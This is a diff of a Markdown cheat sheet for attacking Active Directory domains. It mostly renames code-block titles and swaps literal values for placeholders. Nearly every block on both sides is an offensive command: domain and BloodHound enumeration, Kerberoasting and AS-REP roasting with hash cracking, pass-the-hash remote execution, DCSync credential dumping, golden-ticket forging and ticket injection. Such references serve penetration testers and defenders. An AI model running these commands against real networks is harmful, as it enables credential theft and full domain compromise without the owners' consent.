@@ -40,46 +40,46 @@ Replace `domain.com`, example identities, `192.0.2.20`, and uppercase hash or ti
 
 <details open>
 
-<summary>Domain Enumeration</summary>
+<summary>Enumeration</summary>
 
-{% code title="List domain user accounts" overflow="wrap" %}
-```powershell
+{% code title="List all domain users" overflow="wrap" %}
+```text
 net user /domain
 ```
 {% endcode %}
 
-{% code title="Inspect Domain Admins membership" overflow="wrap" %}
-```powershell
+{% code title="List Domain Admins group members" overflow="wrap" %}
+```text
 net group "Domain Admins" /domain
 ```
 {% endcode %}
 
-{% code title="Identify domain controllers" overflow="wrap" %}
-```powershell
-nltest /dclist:domain.com
+{% code title="List domain controllers" overflow="wrap" %}
+```text
+nltest /dclist:<domain>
 ```
 {% endcode %}
 
-{% code title="Enumerate users with Active Directory PowerShell" overflow="wrap" %}
-```powershell
+{% code title="PowerShell: enumerate all AD users" overflow="wrap" %}
+```text
 Get-ADUser -Filter * -Properties * | Select Name,SamAccountName,Enabled
 ```
 {% endcode %}
 
-{% code title="Retrieve Domain Admins with PowerShell" overflow="wrap" %}
-```powershell
+{% code title="PowerShell: Domain Admins members" overflow="wrap" %}
+```text
 Get-ADGroupMember "Domain Admins" | Select Name,SamAccountName
 ```
 {% endcode %}
 
-{% code title="Query user objects over LDAP" overflow="wrap" %}
-```bash
-ldapsearch -H ldap://192.0.2.20 -x -b "dc=domain,dc=com" "(objectClass=user)" sAMAccountName
+{% code title="LDAP enumeration of users" overflow="wrap" %}
+```text
+ldapsearch -H ldap://<DC_IP> -x -b "dc=domain,dc=com" "(objectClass=user)" sAMAccountName
 ```
 {% endcode %}
 
-{% code title="Collect BloodHound relationship data" overflow="wrap" %}
-```bash
+{% code title="BloodHound collection" overflow="wrap" %}
+```text
 bloodhound-python -u user -p pass -d domain.com -c All --zip
 ```
 {% endcode %}
@@ -90,20 +90,20 @@ bloodhound-python -u user -p pass -d domain.com -c All --zip
 
 <summary>Kerberoasting</summary>
 
-{% code title="Request service-ticket hashes with Impacket" overflow="wrap" %}
-```bash
-python3 GetUserSPNs.py domain.com/user:password -dc-ip 192.0.2.20 -request
+{% code title="impacket: get TGS hashes" overflow="wrap" %}
+```text
+python3 GetUserSPNs.py domain.com/user:password -dc-ip <DC_IP> -request
 ```
 {% endcode %}
 
-{% code title="Export Kerberos service-ticket hashes" overflow="wrap" %}
-```powershell
-.\Rubeus.exe kerberoast /outfile:hashes.txt
+{% code title="Windows: Kerberoast all SPNs" overflow="wrap" %}
+```text
+Rubeus.exe kerberoast /outfile:hashes.txt
 ```
 {% endcode %}
 
-{% code title="Crack Kerberos TGS hashes" overflow="wrap" %}
-```bash
+{% code title="Crack TGS-REP hashes offline" overflow="wrap" %}
+```text
 hashcat -m 13100 -a 0 hashes.txt rockyou.txt
 ```
 {% endcode %}
@@ -114,20 +114,20 @@ hashcat -m 13100 -a 0 hashes.txt rockyou.txt
 
 <summary>AS-REP Roasting</summary>
 
-{% code title="Request AS-REP material without credentials" overflow="wrap" %}
-```bash
-python3 GetNPUsers.py domain.com/ -dc-ip 192.0.2.20 -usersfile users.txt -no-pass
+{% code title="Get AS-REP for accounts with no pre-auth" overflow="wrap" %}
+```text
+python3 GetNPUsers.py domain.com/ -dc-ip <DC_IP> -usersfile users.txt -no-pass
 ```
 {% endcode %}
 
-{% code title="Export accounts without pre-authentication" overflow="wrap" %}
-```powershell
-.\Rubeus.exe asreproast /outfile:asrep_hashes.txt
+{% code title="Windows AS-REP roasting" overflow="wrap" %}
+```text
+Rubeus.exe asreproast /outfile:asrep_hashes.txt
 ```
 {% endcode %}
 
 {% code title="Crack AS-REP hashes" overflow="wrap" %}
-```bash
+```text
 hashcat -m 18200 -a 0 asrep_hashes.txt rockyou.txt
 ```
 {% endcode %}
@@ -138,20 +138,20 @@ hashcat -m 18200 -a 0 asrep_hashes.txt rockyou.txt
 
 <summary>Pass-the-Hash</summary>
 
-{% code title="Authenticate over SMB with Impacket PsExec" overflow="wrap" %}
-```bash
+{% code title="impacket: PtH with psexec" overflow="wrap" %}
+```text
 python3 psexec.py -hashes :NTLM_HASH domain/user@target
 ```
 {% endcode %}
 
-{% code title="Validate an NTLM hash over SMB" overflow="wrap" %}
-```bash
+{% code title="CrackMapExec: PtH SMB" overflow="wrap" %}
+```text
 crackmapexec smb target -u user -H NTLM_HASH
 ```
 {% endcode %}
 
-{% code title="Execute through WMI using an NTLM hash" overflow="wrap" %}
-```bash
+{% code title="impacket: PtH WMI exec" overflow="wrap" %}
+```text
 python3 wmiexec.py -hashes :NTLM_HASH domain/user@target
 ```
 {% endcode %}
@@ -160,17 +160,17 @@ python3 wmiexec.py -hashes :NTLM_HASH domain/user@target
 
 <details open>
 
-<summary>Directory Replication</summary>
+<summary>DCSync</summary>
 
-{% code title="Retrieve domain credential material with Impacket" overflow="wrap" %}
-```bash
-python3 secretsdump.py domain/user:pass@192.0.2.20
+{% code title="Dump all domain hashes" overflow="wrap" %}
+```text
+python3 secretsdump.py domain/user:pass@<DC_IP>
 ```
 {% endcode %}
 
-{% code title="Request the KRBTGT account through DCSync" overflow="wrap" %}
-```powershell
-.\mimikatz.exe "lsadump::dcsync /domain:domain.com /user:krbtgt" "exit"
+{% code title="DCSync for KRBTGT hash" overflow="wrap" %}
+```text
+mimikatz # lsadump::dcsync /domain:domain.com /user:krbtgt
 ```
 {% endcode %}
 
@@ -178,29 +178,35 @@ python3 secretsdump.py domain/user:pass@192.0.2.20
 
 <details open>
 
-<summary>Kerberos Ticket Operations</summary>
+<summary>Golden Ticket</summary>
 
-{% code title="Create and inject a Golden Ticket" overflow="wrap" %}
-```powershell
-.\mimikatz.exe "kerberos::golden /user:Administrator /domain:domain.com /sid:DOMAIN_SID /krbtgt:KRBTGT_NTLM_HASH /ptt" "exit"
+{% code title="Create + inject golden ticket" overflow="wrap" %}
+```text
+mimikatz # kerberos::golden /user:Administrator /domain:domain.com /sid:<SID> /krbtgt:<NTLM> /ptt
 ```
 {% endcode %}
 
-{% code title="Load an existing Kerberos ticket" overflow="wrap" %}
-```powershell
-.\mimikatz.exe "kerberos::ptt ticket.kirbi" "exit"
+{% code title="Inject existing ticket" overflow="wrap" %}
+```text
+mimikatz # kerberos::ptt ticket.kirbi
 ```
 {% endcode %}
 
-{% code title="Inject a base64-encoded ticket with Rubeus" overflow="wrap" %}
-```powershell
-.\Rubeus.exe ptt /ticket:BASE64_TICKET
+</details>
+
+<details open>
+
+<summary>Pass-the-Ticket</summary>
+
+{% code title="Inject ticket into current session" overflow="wrap" %}
+```text
+Rubeus.exe ptt /ticket:<base64_ticket>
 ```
 {% endcode %}
 
-{% code title="Request a service ticket while impersonating a user" overflow="wrap" %}
-```bash
-python3 getST.py -spn cifs/server.domain.com -impersonate Administrator domain.com/user:pass
+{% code title="Get service ticket" overflow="wrap" %}
+```text
+python3 getST.py -spn cifs/<target> -impersonate Administrator domain.com/user:pass
 ```
 {% endcode %}
 
